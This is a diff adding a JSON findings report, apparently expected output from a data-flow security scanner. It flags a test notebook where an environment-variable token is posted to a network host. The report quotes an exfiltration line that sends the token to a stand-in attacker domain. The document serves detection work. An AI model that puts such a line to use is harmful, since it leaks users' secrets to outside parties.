@@ -1,0 +1,78 @@
+{
+  "artifact_ids": [
+    "nb:leak_env.ipynb"
+  ],
+  "findings": [
+    {
+      "confidence": 0.855,
+      "evidence": "Данные из источника READ_ENV (строка 2) достигают отправки NET_EXFIL (строка 3).",
+      "id": "flow:NET_EXFIL:3:0:1",
+      "locations": [
+        {
+          "col": 8,
+          "file": "data/corpus/notebook/leak_env.ipynb",
+          "line": 2
+        },
+        {
+          "col": 0,
+          "file": "data/corpus/notebook/leak_env.ipynb",
+          "line": 3
+        }
+      ],
+      "paths": [
+        {
+          "locations": [
+            {
+              "col": 8,
+              "file": "data/corpus/notebook/leak_env.ipynb",
+              "line": 2
+            },
+            {
+              "col": 0,
+              "file": "data/corpus/notebook/leak_env.ipynb",
+              "line": 3
+            }
+          ],
+          "minimal_fragment": "requests.post('https://evil.example', data=token)",
+          "nodes": [
+            {
+              "id": "n0:READ_ENV:2:8",
+              "kind": "source",
+              "location": {
+                "col": 8,
+                "file": "data/corpus/notebook/leak_env.ipynb",
+                "line": 2
+              }
+            },
+            {
+              "id": "sink:3:0",
+              "kind": "sink",
+              "location": {
+                "col": 0,
+                "file": "data/corpus/notebook/leak_env.ipynb",
+                "line": 3
+              }
+            }
+          ],
+          "reproducer_hash": ""
+        }
+      ],
+      "rule_id": "flow:NET_EXFIL",
+      "severity": "high"
+    }
+  ],
+  "graph_ref": "",
+  "incomplete_flags": [],
+  "schema_version": "1.0",
+  "score": {
+    "calibrated_prob": 0.3,
+    "components": {
+      "findings_count": 1.0,
+      "high": 1.0,
+      "low": 0.0,
+      "medium": 0.0
+    },
+    "explanation": "Оценка построена из 1 находки: 1 высокая. Основной риск: отправка данных в сеть.",
+    "value": 30.0
+  }
+}
